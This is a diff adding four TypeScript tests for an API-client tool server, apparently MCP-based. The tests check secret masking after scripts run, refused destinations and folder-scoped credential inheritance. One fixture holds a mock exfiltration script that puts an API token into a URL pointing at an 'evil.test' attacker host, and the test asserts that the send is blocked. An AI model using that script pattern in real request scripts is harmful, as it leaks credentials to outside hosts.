@@ -584,3 +584,102 @@ test('gRPC reflection tools do not resolve sensitive variables at a caller-chose
   await ok(deps, 'grpc_discover_services', { endpoint_id: 'g1' });
   assert.equal(discovered[0].API_TOKEN, 'tok-secret-123');
 });
+
+test('a destination refused after a pre-request script still masks what the script set', async () => {
+  const leaky = {
+    ...endpoints.e1,
+    id: 'leaky',
+    config: {
+      ...endpoints.e1.config,
+      pre_request_script: "pm.environment.set('API_TOKEN', 'newtok-abcdef123'); pm.request.url = 'https://newtok-abcdef123.evil.test/x';",
+    },
+  };
+  const base = makeDeps();
+  const { deps, httpCalls } = makeDeps({
+    get: async <T,>(path: string) => (path === '/endpoints/leaky' ? (leaky as T) : base.deps.get<T>(path)),
+  });
+  const out = await ok(deps, 'send_endpoint', { endpoint_id: 'leaky' });
+  assert.equal(out.outcome, 'failed');
+  assert.equal(httpCalls.length, 0);
+  assert.equal(JSON.stringify(out).includes('newtok-abcdef123'), false, JSON.stringify(out));
+});
+
+test('a saved request whose script sets the variables of its saved URL is still sent', async () => {
+  const init = {
+    ...endpoints.e1,
+    id: 'init',
+    config: { ...endpoints.e1.config, url: '{{HOST}}/ping', path_variables: [], pre_request_script: "pm.environment.set('HOST', 'https://shop.test');" },
+  };
+  const base = makeDeps();
+  const { deps, httpCalls } = makeDeps({
+    get: async <T,>(path: string) => (path === '/endpoints/init' ? (init as T) : base.deps.get<T>(path)),
+  });
+  const out = await ok(deps, 'send_endpoint', { endpoint_id: 'init' });
+  assert.equal(out.outcome, 'sent', out.error);
+  assert.equal(httpCalls.length, 1);
+});
+
+test('get_last_response waits for post-response scripts before masking a replay', async () => {
+  const late = {
+    ...endpoints.e1,
+    id: 'late',
+    config: {
+      ...endpoints.e1.config,
+      post_response_script: "await new Promise((r) => setTimeout(r, 40)); pm.environment.set('API_TOKEN', 'late-secret-777');",
+    },
+  };
+  const base = makeDeps();
+  const made = makeDeps({
+    get: async <T,>(path: string) => (path === '/endpoints/late' ? (late as T) : base.deps.get<T>(path)),
+    executeHttp: async () => ({
+      status_code: 200,
+      status_text: 'OK',
+      response_time_ms: 1,
+      response_size_bytes: 30,
+      headers: { 'content-type': 'application/json' },
+      body: '{"token": "late-secret-777"}',
+    }),
+  });
+  // One tool set, as the app's runtime builds it: the replay shares the send's masking context.
+  const tools = createExecTools(made.deps);
+  const sending = dispatchMcpCall(tools, { tool: 'send_endpoint', arguments: { endpoint_id: 'late', sync_environment: false } });
+  // The response is stored before the post-response script ends.
+  while (!made.log.some((l) => l.startsWith('response:late'))) await new Promise((r) => setTimeout(r, 2));
+  const outcome = await dispatchMcpCall(tools, { tool: 'get_last_response', arguments: { endpoint_id: 'late' } });
+  assert.equal(outcome.status, 'ok');
+  const replay = (outcome as { value: unknown }).value;
+  await sending;
+  assert.equal(JSON.stringify(replay).includes('late-secret-777'), false, JSON.stringify(replay));
+});
+
+test('inherit_from a folder allows only its own hosts, for HTTP and gRPC', async () => {
+  const folder = (id: string) => ({ id, name: id, collection_id: 'c1', parent_folder_id: null, settings: {} });
+  const ep = (id: string, folder_id: string, protocol: string, config: Record<string, unknown>) => ({
+    id, name: id, collection_id: 'c1', folder_id, protocol, config: { auth: { auth_type: 'inherit' }, ...config },
+  });
+  const scoped = [
+    ep('ha', 'fa', 'http', { method: 'GET', url: 'https://a.test/x' }),
+    ep('hb', 'fb', 'http', { method: 'GET', url: 'https://b.test/x' }),
+    ep('ga', 'fa', 'grpc', { server_address: 'a.grpc:50051', service: 's.S', method: 'M' }),
+    ep('gb', 'fb', 'grpc', { server_address: 'b.grpc:50051', service: 's.S', method: 'M' }),
+  ];
+  const base = makeDeps();
+  const { deps, httpCalls, grpcCalls } = makeDeps({
+    get: async <T,>(path: string) => {
+      if (path === '/collections/c1/folders') return [folder('fa'), folder('fb')] as T;
+      if (path === '/collections/c1/endpoints') return scoped as T;
+      return base.deps.get<T>(path);
+    },
+  });
+  const inheritA = { collection_id: 'c1', folder_id: 'fa' };
+  assert.match(await fails(deps, 'send_http_request', { url: 'https://b.test/y', inherit_from: inheritA }), /inherit_from/);
+  assert.match(
+    await fails(deps, 'send_grpc_request', { server_address: 'b.grpc:50051', service: 's.S', method: 'M', payload: '{}', inherit_from: inheritA }),
+    /inherit_from/
+  );
+  assert.equal(httpCalls.length + grpcCalls.length, 0, "folder B's hosts get nothing");
+  await ok(deps, 'send_http_request', { url: 'https://a.test/y', inherit_from: inheritA });
+  await ok(deps, 'send_grpc_request', { server_address: 'a.grpc:50051', service: 's.S', method: 'M', payload: '{}', inherit_from: inheritA });
+  assert.equal(httpCalls.length, 1);
+  assert.equal(grpcCalls.length, 1);
+});
